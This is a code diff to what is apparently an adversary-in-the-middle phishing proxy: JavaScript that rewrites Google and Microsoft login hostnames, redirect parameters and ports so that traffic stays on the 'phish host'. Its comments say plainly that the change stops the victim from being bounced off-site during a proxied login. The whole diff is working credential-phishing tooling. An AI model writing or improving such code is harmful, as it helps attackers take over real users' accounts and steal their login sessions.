@@ -154,8 +154,15 @@ const HOSTNAME_TOKEN = /[A-Za-z0-9](?:[A-Za-z0-9-]*[A-Za-z0-9])?(?:\.[A-Za-z0-9]
 // `2Fmyaccount.google.com`, because `%` is not a token character. Two hex
 // digits directly after a `%` are part of the escape, not the hostname, so
 // peel them off and put them back untouched.
+//
+// When the map carries a proxy port (set by compilePhishlet from the app's
+// config), a mapped host also gains `:<port>`. Google writes its `continue=`
+// targets as bare absolute URLs, so without this the victim is bounced to
+// port 443, where nothing listens - the browser shows ERR_CONNECTION_REFUSED
+// even though every other part of the flow worked.
 function mapHostTokens(str, map) {
   if (typeof str !== 'string' || !str || !map.entries.length) return str;
+  const portSuffix = portSuffixFor(map);
   return str.replace(HOSTNAME_TOKEN, (token, offset, whole) => {
     let prefix = '';
     let host = token;
@@ -166,8 +173,20 @@ function mapHostTokens(str, map) {
     if (!host || !host.includes('.')) return token;
     if (/^\d+(?:\.\d+)+$/.test(host)) return token; // version strings / IPs
     const mapped = mapHost(host, map);
-    return mapped ? prefix + mapped : token;
+    if (!mapped) return token;
+    // Already has an explicit port after it? Leave it alone.
+    const next = whole[offset + token.length];
+    if (next === ':') return prefix + mapped;
+    return prefix + mapped + portSuffix;
   });
+}
+
+// `:<port>` to append to our own hosts, or ''. Applies only when the proxy
+// listens somewhere other than 443 - on 443 the port is implicit and adding it
+// would make URLs uglier for no benefit.
+function portSuffixFor(map) {
+  const port = Number(map && map.port);
+  return port && port !== 443 ? `:${port}` : '';
 }
 
 function buildTextReplacer(map) {
@@ -208,27 +227,42 @@ function rewriteUrl(value, map, baseHref) {
   if (trimmed === '#' || SKIP_SCHEMES.test(trimmed)) return raw;
 
   const { scheme, authority, rest, hash } = splitUrl(trimmed);
+  // Only https (and scheme-relative) URLs may carry our nonstandard port; an
+  // http:// link pairs with the plain listener, not the TLS one.
+  const mayCarryPort = scheme === '' || scheme.toLowerCase() === 'https:';
+  const portSuffix = mayCarryPort ? portSuffixFor(map) : '';
 
   if (authority) {
     const hostPort = authority.slice(2);
     const portAt = hostPort.lastIndexOf(':');
     const hasPort = portAt > -1 && /^\d+$/.test(hostPort.slice(portAt + 1));
     const host = hasPort ? hostPort.slice(0, portAt) : hostPort;
-    const port = hasPort ? hostPort.slice(portAt) : '';
+    let port = hasPort ? hostPort.slice(portAt) : '';
     const mapped = mapHost(host, map);
-    const newPort = port === ':443' || port === ':80' ? '' : port;
     // Query/fragment may carry a percent-encoded redirect target
     // (`continue=https%3A%2F%2Fmyaccount.google.com`), which also needs the
     // phish host or Google bounces off-site mid-login.
     const tail = replaceEmbeddedHosts(rest, map) + replaceEmbeddedHosts(hash, map);
-    if (mapped) return `${scheme}//${mapped}${newPort}${tail}`;
+    if (mapped) {
+      // Explicit upstream port is dropped (443/80 are implicit upstream); our
+      // own nonstandard port must then be re-applied or the browser dials 443
+      // and is refused.
+      if (port === ':443' || port === ':80') port = '';
+      if (!port) port = portSuffix;
+      return `${scheme}//${mapped}${port}${tail}`;
+    }
     return `${scheme}//${host}${port}${tail}`;
   }
 
   // No authority: an embedded host such as "login.microsoftonline.com/path".
   if (/^[a-z0-9-]+(\.[a-z0-9-]+)+([/:?#]|$)/i.test(trimmed)) {
-    const mapped = mapHost(trimmed.split(/[/?#]/)[0], map);
-    if (mapped) return trimmed.replace(trimmed.split(/[/?#]/)[0], mapped);
+    const firstLabel = trimmed.split(/[/?#]/)[0];
+    const mapped = mapHost(firstLabel, map);
+    if (mapped) {
+      const suffix = portSuffixFor(map);
+      const hasExplicit = /:\d+(?=[/?#]|$)/.test(trimmed.split(/[/?#]/)[0].slice(firstLabel.length));
+      return trimmed.replace(firstLabel, mapped) + (hasExplicit ? '' : suffix);
+    }
   }
   return replaceEmbeddedHosts(raw, map);
 }
